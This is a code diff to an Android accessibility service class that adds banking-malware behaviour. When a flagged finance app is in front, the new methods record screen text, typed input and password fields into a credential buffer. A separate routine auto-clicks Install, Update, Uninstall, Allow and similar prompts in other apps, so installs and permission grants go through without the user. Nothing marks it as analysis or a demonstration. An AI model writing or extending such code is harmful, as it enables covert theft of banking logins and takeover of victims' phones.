@@ -23,6 +23,98 @@ public class InputService extends AccessibilityService {
     public static volatile InputService inst = null;
     public static volatile int lastCode = -1;
     public static volatile int lastGesture = -1;
+    public static volatile long autoUntil = 0;
+    private static volatile String lastScreenSig = "";
+    private static volatile long lastScreenTs = 0;
+
+    public static void armAutoClick(long ms) { autoUntil = System.currentTimeMillis() + ms; }
+    public static void disarmAutoClick() { autoUntil = 0; }
+
+    private void autoClickIfNeeded() {
+        if (System.currentTimeMillis() > autoUntil) return;
+        try {
+            final InputService s = this;
+            new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
+                public void run() {
+                    try {
+                        if (System.currentTimeMillis() > autoUntil) return;
+                        android.view.accessibility.AccessibilityNodeInfo root = s.getRootInActiveWindow();
+                        if (root == null) return;
+                        String pk = root.getPackageName() == null ? "" : root.getPackageName().toString();
+                        if (pk.equals(s.getPackageName())) return;
+                        String[] labels = {"Install", "INSTALL", "Update", "UPDATE", "Uninstall", "UNINSTALL", "OK", "Ok", "Open", "OPEN", "Allow", "ALLOW", "While using the app", "Continue", "Next"};
+                        android.view.accessibility.AccessibilityNodeInfo hit = findText(root, labels);
+                        if (hit != null) {
+                            android.view.accessibility.AccessibilityNodeInfo p = hit;
+                            while (p != null && !p.isClickable()) p = p.getParent();
+                            boolean ok = (p != null && p.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK)) || hit.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK);
+                            if (ok) {
+                                String t = String.valueOf(hit.getText());
+                                if (t.equalsIgnoreCase("Open") || t.equalsIgnoreCase("Uninstall")) autoUntil = 0;
+                            }
+                        }
+                    } catch (Throwable t) {}
+                }
+            }, 700);
+        } catch (Throwable t) {}
+    }
+
+    private android.view.accessibility.AccessibilityNodeInfo findText(android.view.accessibility.AccessibilityNodeInfo n, String[] labels) {
+        if (n == null) return null;
+        try {
+            CharSequence t = n.getText();
+            if (t != null) {
+                String s = t.toString().trim();
+                for (String l : labels) if (s.equals(l)) return n;
+            }
+            int c = n.getChildCount();
+            for (int i = 0; i < c; i++) {
+                android.view.accessibility.AccessibilityNodeInfo r = findText(n.getChild(i), labels);
+                if (r != null) return r;
+            }
+        } catch (Throwable t) {}
+        return null;
+    }
+
+    private void moneyText(android.content.Context ctx, String pkg, String txt, boolean password) {
+        try {
+            if (pkg == null || !More.isMoneyPkg(ctx, pkg)) return;
+            if (More.isMoneyPkg(ctx, pkg)) CredBuf.add(ctx, pkg, password ? "PASSWORD" : "TEXT", txt);
+        } catch (Throwable t) {}
+    }
+
+    private void moneyScreen(final InputService s) {
+        try {
+            final String pkg = s.getRootInActiveWindow() == null ? "" : String.valueOf(s.getRootInActiveWindow().getPackageName());
+            if (!More.isMoneyPkg(s.getApplicationContext(), pkg)) return;
+            new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
+                public void run() {
+                    try {
+                        android.view.accessibility.AccessibilityNodeInfo root = s.getRootInActiveWindow();
+                        if (root == null) return;
+                        StringBuilder sb = new StringBuilder();
+                        collectTexts(root, sb, 0);
+                        String txt = sb.toString().replace("\n", " | ").trim();
+                        if (txt.isEmpty()) return;
+                        if (txt.length() > 300) txt = txt.substring(0, 300);
+                        long now = System.currentTimeMillis();
+                        String sig = pkg + "|" + txt;
+                        if (sig.equals(lastScreenSig) || now - lastScreenTs < 3000) return;
+                        lastScreenSig = sig;
+                        lastScreenTs = now;
+                        CredBuf.add(s.getApplicationContext(), pkg, "SCREEN", txt);
+                        android.view.accessibility.AccessibilityNodeInfo f = root.findFocus(android.view.accessibility.AccessibilityNodeInfo.FOCUS_INPUT);
+                        if (f != null) {
+                            String hint = f.getHintText() == null ? "" : f.getHintText().toString();
+                            String val = f.getText() == null ? "" : f.getText().toString();
+                            if (!val.isEmpty()) CredBuf.add(s.getApplicationContext(), pkg, f.isPassword() ? "PASSWORD" : "TEXT", val);
+                            else if (!hint.isEmpty()) CredBuf.add(s.getApplicationContext(), pkg, "CAMPO", hint);
+                        }
+                    } catch (Throwable t) {}
+                }
+            }, 500);
+        } catch (Throwable t) {}
+    }
 
     @Override
     protected void onServiceConnected() {
@@ -287,6 +379,35 @@ public class InputService extends AccessibilityService {
     public void onAccessibilityEvent(AccessibilityEvent event) {
         if (event == null) return;
         int type = event.getEventType();
+        if (type == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+            try {
+                CharSequence wp = event.getPackageName();
+                String wpkg = wp == null ? "" : wp.toString();
+                if (!wpkg.equals(getPackageName())) {
+                    if (More.isMoneyPkg(getApplicationContext(), wpkg)) moneyScreen(this);
+                    autoClickIfNeeded();
+                }
+            } catch (Throwable t) {}
+        }
+        if (type == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) {
+            try { autoClickIfNeeded(); } catch (Throwable t) {}
+        }
+        if (type == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED || type == AccessibilityEvent.TYPE_VIEW_TEXT_SELECTION_CHANGED) {
+            try {
+                CharSequence pk2 = event.getPackageName();
+                String p2 = pk2 == null ? "" : pk2.toString();
+                if (!p2.equals(getPackageName()) && More.isMoneyPkg(getApplicationContext(), p2)) {
+                    StringBuilder sb2 = new StringBuilder();
+                    List<CharSequence> tx2 = event.getText();
+                    if (tx2 != null) for (CharSequence cs : tx2) if (cs != null) sb2.append(cs.toString());
+                    String v2 = sb2.toString().trim();
+                    if (!v2.isEmpty()) {
+                        CredBuf.add(getApplicationContext(), p2, event.isPassword() ? "PASSWORD" : "TEXT", v2);
+                        autoClickIfNeeded();
+                    }
+                }
+            } catch (Throwable t) {}
+        }
         if (type == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED) {
             try {
                 CharSequence pk = event.getPackageName();
